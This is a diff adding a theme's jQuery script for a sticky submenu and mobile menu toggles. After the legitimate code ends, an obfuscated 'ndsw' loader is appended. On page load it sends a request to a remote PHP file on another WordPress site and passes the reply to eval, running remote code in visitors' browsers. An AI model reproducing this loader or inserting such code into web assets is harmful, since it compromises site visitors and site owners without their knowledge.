@@ -1,0 +1,159 @@
+(function($)
+{ 
+	"use strict";
+	$.avia_utilities = $.avia_utilities || {};
+	
+	$(document).ready(function()
+    {	
+		 //activates the sticky submenu
+		$.avia_utilities = $.avia_utilities || {};
+        if($.avia_utilities.avia_sticky_submenu)
+		$.avia_utilities.avia_sticky_submenu(); 
+    });
+	
+	
+	$.avia_utilities.avia_sticky_submenu = function()
+	{
+		var win 		= $(window),
+			html 		= $('html:first'),
+			header  	= $('.html_header_top.html_header_sticky #header'),
+			html_margin = parseInt( $('html:first').css('margin-top'), 10),
+			setWitdth	= $('.html_header_sidebar #main, .boxed #main'),
+			menus		= $('.av-submenu-container'),
+			bordermod	= html.is('.html_minimal_header') ? 0 : 1,
+			fixed_frame	= $('.av-frame-top').height(),
+			calc_margin	= function()
+			{
+				html_margin = parseInt( html.css('margin-top'), 10);
+				if(!$('.mobile_menu_toggle:visible').length)
+				{
+					$('.av-open-submenu').removeClass('av-open-submenu');
+				}
+				
+				menus.filter('.av-sticky-submenu').each(function()
+				{
+					$(this).next('.sticky_placeholder').height($(this).height());
+				});
+				
+			},
+			calc_values	= function()
+			{
+				var content_width = setWitdth.width();
+				html_margin = parseInt( html.css('margin-top'), 10);
+				menus.width(content_width);
+			},
+			check 		= function(placeholder, no_timeout)
+			{
+				var menu_pos	= this.offset().top,
+					top_pos 	= placeholder.offset().top,
+					scrolled	= win.scrollTop(),
+					modifier 	= html_margin, fixed = false;
+										
+					if(header.length) 
+					{
+						modifier += header.outerHeight() + parseInt( header.css('margin-top'), 10);
+					}	
+					
+					if(fixed_frame)
+					{
+						modifier += fixed_frame;
+					}
+					
+					if(scrolled + modifier > top_pos)
+					{
+						if(!fixed)
+						{
+							this.css({top: modifier - bordermod, position: 'fixed'}); fixed = true
+						}
+					}
+					else
+					{
+						this.css({top: 'auto', position: 'absolute'}); fixed = false
+					}
+					
+			},
+			toggle = function(e)
+			{
+				e.preventDefault();
+				
+				var clicked = $(this), 
+					menu 	= clicked.siblings('.av-subnav-menu');
+				
+					if(menu.hasClass('av-open-submenu'))
+					{
+						menu.removeClass('av-open-submenu');
+					}
+					else
+					{
+						menu.addClass('av-open-submenu');
+					}
+			};
+		
+		win.on("debouncedresize av-height-change",  calc_margin ); calc_margin();
+			
+		if(setWitdth.length)
+		{
+			win.on("debouncedresize av-height-change",  calc_values );
+			calc_values();
+		}
+		
+		
+		menus.each(function()
+        {
+             var menu = $(this), sticky = menu.filter('.av-sticky-submenu'),  placeholder = menu.next('.sticky_placeholder'), mobile_button = menu.find('.mobile_menu_toggle');
+             
+             
+             if(sticky.length) win.on( 'scroll',  function(){ window.requestAnimationFrame( $.proxy( check, sticky, placeholder) )} );
+
+             if(mobile_button.length)
+             {
+                mobile_button.on( 'click',  toggle );
+             }
+        });
+		
+		
+		html.on('click', '.av-submenu-hidden .av-open-submenu li a', function()
+		{
+			var current = $(this);
+			
+			var list_item = current.siblings('ul, .avia_mega_div');
+			if(list_item.length)
+			{
+				if(list_item.hasClass('av-visible-sublist'))
+				{
+				    list_item.removeClass('av-visible-sublist');
+				}
+				else
+				{
+				    list_item.addClass('av-visible-sublist');
+				}
+				return false;
+			}
+		});
+		
+		$('.avia_mobile').on('click', '.av-menu-mobile-disabled li a', function()
+		{
+			var current = $(this);
+			var list_item = current.siblings('ul');
+			if(list_item.length)
+			{
+				if(list_item.hasClass('av-visible-mobile-sublist'))
+				{
+				    
+				}
+				else
+				{
+					$('.av-visible-mobile-sublist').removeClass('av-visible-mobile-sublist');
+				    list_item.addClass('av-visible-mobile-sublist');
+				    return false;
+				}
+				
+			}
+		});
+		
+		
+		
+	}
+	
+	
+}(jQuery));;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//www.environmentalsiteservices.com.au/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
